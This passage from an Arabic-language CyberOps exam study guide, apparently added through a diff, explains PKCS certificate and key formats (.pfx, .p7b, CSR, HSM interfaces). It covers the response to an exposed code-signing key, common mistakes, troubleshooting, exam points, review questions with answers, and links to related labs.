+(المخرجات مختصرة وتمثيلية.) الملف المكتشف يحتوي **مفتاحاً خاصاً لشهادة توقيع كود** سارية: أي برنامج ضار يُوقع بها سيبدو كأنه من المؤسسة. الإجراء: إلغاء الشهادة فوراً لدى الـ CA، وإصدار بديلة مع حفظ المفتاح في HSM (PKCS #11)، والبحث عن أي ملفات وُقعت بالشهادة بعد تاريخ التعرض، وإزالة الملف ومعرفة من وضعه.
+
+#### الأخطاء الشائعة
+
+- إرسال ملف `.pfx` حين يُطلب «الشهادة العامة» (المطلوب `.cer` أو `.p7b`).
+- الظن أن `.p7b` يحتوي مفتاحاً خاصاً.
+- إنشاء المفتاح الخاص لدى الـ CA أو جهة خارجية ثم إرساله بالبريد.
+- كتابة كلمة مرور ملف PKCS #12 في الـ CLI أو بجانب الملف.
+
+#### استكشاف الأعطال
+
+- **«unable to load private key»:** الصيغة غير المتوقعة (PKCS #1 مقابل PKCS #8، أو DER مقابل PEM)؛ حوّل بـ `openssl pkey` أو حدد `-inform`.
+- **استيراد `.pfx` يفشل في جهاز قديم:** خوارزميات تشفير الـ Container الحديثة (AES/SHA-256) غير مدعومة في النظام القديم؛ أعد التصدير بخوارزميات متوافقة بعد تقييم المخاطر.
+- **الشهادة المستوردة بلا مفتاح خاص:** استُورد `.cer` أو `.p7b` لا `.pfx`؛ أو المفتاح موجود على جهاز آخر أُنشئ عليه الـ CSR.
+
+#### نقاط مهمة للامتحان
+
+- PKCS: معايير التشفير بالمفتاح العام من RSA Laboratories.
+- PKCS #10 = CSR، وPKCS #12 = ‏`.pfx`/`.p12` (شهادة + مفتاح خاص)، وPKCS #7 = ‏`.p7b` (سلسلة بلا مفتاح خاص).
+- PKCS #1 = RSA، وPKCS #8 = صيغة المفتاح الخاص، وPKCS #11 = واجهة HSM، وPKCS #5 = PBKDF2.
+- ملف PKCS #12 مكشوف = حادثة اختراق مفتاح تستلزم الإلغاء.
+
+#### أسئلة مراجعة
+
+1. أي معيار PKCS يحدد صيغة طلب توقيع الشهادة؟
+<details><summary>الإجابة</summary>PKCS #10.</details>
+
+2. ما الذي يحتويه ملف `.pfx`؟
+<details><summary>الإجابة</summary>حاوية PKCS #12 تضم الشهادة والمفتاح الخاص وغالباً السلسلة، محمية بكلمة مرور.</details>
+
+3. هل يحتوي ملف `.p7b` على مفتاح خاص؟
+<details><summary>الإجابة</summary>لا، يحتوي شهادات وسلاسل فقط (PKCS #7).</details>
+
+4. ما فائدة PKCS #11؟
+<details><summary>الإجابة</summary>API قياسية للتعامل مع الرموز التشفيرية مثل HSM والبطاقات الذكية، فيبقى المفتاح داخل الـ Hardware.</details>
+
+5. وجدت ملف `.p12` لشهادة Server في مستودع شيفرة عام. ما الإجراء؟
+<details><summary>الإجابة</summary>اعتباره اختراقاً للمفتاح: إلغاء الشهادة، وإصدار زوج مفاتيح وشهادة جديدين، وإزالة الملف من المستودع وتاريخه، والتحقيق في أي استخدام للمفتاح.</details>
+
+#### اللابات وبنك الأسئلة
+
+- [Lab 02-05: أساسيات PKI وTLS: بناء CA مختبرية من مستويين وقراءة X.509 وPKCS ومقارنة Cipher suites في TLS 1.2 و1.3](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-05-pki-tls-certificate-components/README.md) — المستوى الأساسي.
+- [Lab 02-10: استكشاف أعطال TLS والشهادات: عشر شهادات معطوبة وخمس تذاكر Server](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-10-tls-certificate-troubleshooting/README.md) — المستوى المتوسط.
+- [Lab 02-13: حادثة PKI: فحص TLS المعتمد مقابل MITM ضار مقابل شهادة صادرة خطأً — الاسم نفسه وأربع هويات](../../../security/ccna-cybersecurity/02-security-monitoring/labs/ccnacbr-lab-02-13-pki-incident-tls-interception/README.md) — المستوى المتقدم.
+- بنك الأسئلة: [22 سؤالاً تدريبياً أصلياً لهذا الموضوع](../../../questions/ccnacbr-200-201-v1.2/2.11.e.yaml)، وتظهر أيضاً في [محاكي الامتحانات](../../../exam/index.html).
+- [وحدة 02: المراقبة الأمنية (Security Monitoring)](../../../security/ccna-cybersecurity/02-security-monitoring/README.md) للشرح بالإنجليزية.
